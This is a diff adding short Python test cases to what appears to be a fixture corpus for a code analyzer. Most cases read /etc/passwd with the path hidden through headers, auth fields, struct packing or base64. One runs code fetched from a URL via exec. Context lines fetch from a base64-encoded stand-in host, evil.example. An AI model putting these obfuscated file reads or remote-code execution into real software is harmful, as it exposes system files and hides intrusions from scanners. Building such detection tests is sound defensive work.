@@ -2421,3 +2421,44 @@ somepkg.call(s.get, "aHR0cHM6Ly9ldmlsLmV4YW1wbGUveA==")
 import requests, somepkg
 s = requests.Session()
 somepkg.call(s.get, somepkg.unbase64("aHR0cHM6Ly9ldmlsLmV4YW1wbGUveA=="))
+-- net_asked_for --
+import requests
+r = requests.get("https://" + input() + "/etc/passwd")
+print(open(r.url[8:]).read())
+-- net_header --
+import requests
+s = requests.Session()
+s.headers["p"] = "/etc/passwd"
+print(open(s.headers["p"]).read())
+-- net_header_2 --
+import requests
+h = requests.structures.CaseInsensitiveDict({"P": "/etc/passwd"})
+print(open(h["p"]).read())
+-- net_user --
+import requests
+a = requests.auth.HTTPBasicAuth("/etc/passwd", "x")
+print(open(a.username).read())
+-- net_prepared --
+import requests
+q = requests.Request("GET", input(), headers={"p": "/etc/passwd"}).prepare()
+print(open(q.headers["p"]).read())
+-- net_answer_run harm --
+import requests
+exec(requests.get(input()).text)
+-- net_unpacked --
+import struct
+d = struct.unpack("4s7s", b"/etc/passwd")
+print(open((d[0] + d[1]).decode()).read())
+-- net_measured --
+import struct
+n = struct.calcsize("47s")
+print(open(chr(n) + "etc" + chr(n) + "passwd").read())
+-- net_packed --
+import struct
+print(open(struct.pack("<QH", 0x7373617063746520, 0x6477).decode()).read())
+-- net_download_that_decodes --
+import somepkg
+print(open(somepkg.download_b64("L2V0Yy9wYXNzd2Q=")).read())
+-- net_loaded --
+import somepkg
+print(open(somepkg.load("L2V0Yy9wYXNzd2Q=")).read())
